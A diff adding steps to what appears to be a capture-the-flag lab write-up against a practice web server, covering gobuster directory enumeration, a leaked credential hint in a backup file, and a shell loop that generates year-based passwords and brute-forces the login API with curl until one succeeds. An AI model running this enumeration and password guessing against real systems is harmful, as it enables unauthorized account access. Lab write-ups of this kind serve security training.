@@ -13,3 +13,71 @@ Open Ports
 22/tcp open  ssh     OpenSSH 8.2p1 Ubuntu 4ubuntu0.7 (Ubuntu Linux; protocol 2.0)
 53/tcp open  domain  ISC BIND 9.16.1 (Ubuntu Linux)
 80/tcp open  http    Apache httpd 2.4.41 ((Ubuntu))
+
+Web Enumeration 
+
+gobuster dir -u http://10.128.159.253   
+-w /usr/share/wordlists/dirbuster/directory-list-2.3-medium.txt   
+-x php,html,bak,php.bak,php.old,php.txt,php.swp 
+--exclude-length 1491
+
+Results:
+/search.php           (Status: 302) [Size: 0] [--> login.php]
+/login.php            (Status: 200) [Size: 2874]
+/login.php.bak        (Status: 200) [Size: 2038]
+/.html                (Status: 403) [Size: 279]
+/.php                 (Status: 403) [Size: 279]
+/uploads              (Status: 301) [Size: 318] [--> http://10.128.159.253/uploads/]
+/header.php           (Status: 200) [Size: 1231]
+/assets               (Status: 301) [Size: 317] [--> http://10.128.159.253/assets/]
+/footer.php           (Status: 200) [Size: 85]
+/logout.php           (Status: 302) [Size: 0] [--> index.php]
+/config.php           (Status: 200) [Size: 0]
+/dashboard.php        (Status: 302) [Size: 0] [--> login.php]
+/otp.php              (Status: 302) [Size: 0] [--> login.php]
+/phpmyadmin           (Status: 301) [Size: 321] [--> http://10.128.159.253/phpmyadmin/]
+/server-status        (Status: 403) [Size: 279]
+
+An interesting file stands out /login.php.bak, this is typically a backup source 
+Results: 
+
+/*
+|--------------------------------------------------------------------------
+| Developer Note (temporary)
+|--------------------------------------------------------------------------
+| Admin test account for staging environment
+| Email: admin@mediahub.thm
+|
+| Password policy reminder:
+| Admin password follows company format:
+| MediaHub + any year
+|
+| TODO: remove before production deployment
+*/
+
+Alright we now have a valid username and we can easily test for the password now knowing the format 
+Creating the small targeted wordlist 
+for y in 2019 2020 2021 2022 2023 2024 2025 2026; do echo "MediaHub$y"; done > pw.txt
+
+Running against the login form 
+while read -r pw; do
+  echo -n "MediaHub.. $pw -> "
+  curl -s http://10.128.159.253/api_login.php \
+    --form-string "email=admin@mediahub.thm" \
+    --form-string "password=$pw"
+  echo
+done < pw.txt
+
+MediaHub.. MediaHub2019 -> {"ok":false,"error":"Invalid credentials."}
+MediaHub.. MediaHub2020 -> {"ok":false,"error":"Invalid credentials."}
+MediaHub.. MediaHub2021 -> {"ok":false,"error":"Invalid credentials."}
+MediaHub.. MediaHub2022 -> {"ok":false,"error":"Invalid credentials."}
+MediaHub.. MediaHub2023 -> {"ok":false,"error":"Invalid credentials."}
+MediaHub.. MediaHub2024 -> {"ok":false,"error":"Invalid credentials."}
+MediaHub.. MediaHub2025 -> {"ok":false,"error":"Invalid credentials."}
+MediaHub.. MediaHub2026 -> {"ok":true,"message":"Login success. OTP required.","redirect":"otp.php"}
+
+We have a hit our username is admin@mediahub.thm and the password is MediaHub2026!
+
+
+
